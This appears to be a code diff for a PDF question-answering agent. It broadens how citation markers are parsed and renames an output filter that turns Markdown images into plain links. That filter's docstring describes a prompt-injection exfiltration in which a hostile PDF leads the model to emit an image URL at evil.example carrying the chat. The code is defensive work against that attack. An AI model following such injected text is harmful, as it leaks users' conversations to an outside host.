@@ -11,6 +11,10 @@ from pdf_agent.document import Chunk
 # Tried in order. Groq counts rate limits per model, so the second one also covers a 429 on the first.
 MODELS = ("openai/gpt-oss-120b", "openai/gpt-oss-20b")
 HISTORY_MESSAGES = 6
+# The prompt asks for [p. 12]. The models also write 【p. 12】 and [page 12]. A bare [12] does not count, because it
+# may be a reference that the document itself uses.
+BRACKETS = str.maketrans("【】", "[]")
+CITATION = re.compile(r"\[[^\]]*?\bp(?:p|ages?)?\b\.?([\s\d,–-]+)\]")  # noqa: RUF001
 NOT_FOUND = "I could not find this in the document."
 
 SYSTEM_PROMPT = f"""You answer questions about one PDF, using only the excerpts in the last message.
@@ -52,18 +56,18 @@ def stream_answer(llm, question: str, excerpts: list[Chunk], history: list[BaseM
         *history[-HISTORY_MESSAGES:],
         HumanMessage(f"{context}\n\nQuestion: {question}"),
     ]
-    return strip_images(chunk.content for chunk in llm.stream(messages))
+    return clean(chunk.content for chunk in llm.stream(messages))
 
 
-def strip_images(tokens: Iterable[str]) -> Iterator[str]:
-    """Turn Markdown images into plain links.
+def clean(tokens: Iterable[str]) -> Iterator[str]:
+    """Write all brackets as [ ], and turn Markdown images into plain links.
 
     A hostile PDF can talk the model into writing ![](https://evil.example/?q=<chat>). The browser would
     request that URL, and so leak the chat, as soon as the image renders.
     """
     held = ""
     for token in tokens:
-        text = held + token
+        text = held + token.translate(BRACKETS)
         body = text.rstrip("!")
         held = text[len(body) :]  # the "[" may arrive in the next token
         yield re.sub(r"!+\[", "[", body)
@@ -72,6 +76,6 @@ def strip_images(tokens: Iterable[str]) -> Iterator[str]:
 
 def check_citations(answer: str, excerpts: list[Chunk]) -> tuple[list[int], list[int]]:
     """Return the cited pages that the model was shown, and the ones that it made up."""
-    cited = sorted({int(n) for n in re.findall(r"\[p\.\s*(\d+)\]", answer)})
+    cited = sorted({int(n) for pages in CITATION.findall(answer) for n in re.findall(r"\d+", pages)})
     shown = {c.page for c in excerpts}
     return [p for p in cited if p in shown], [p for p in cited if p not in shown]
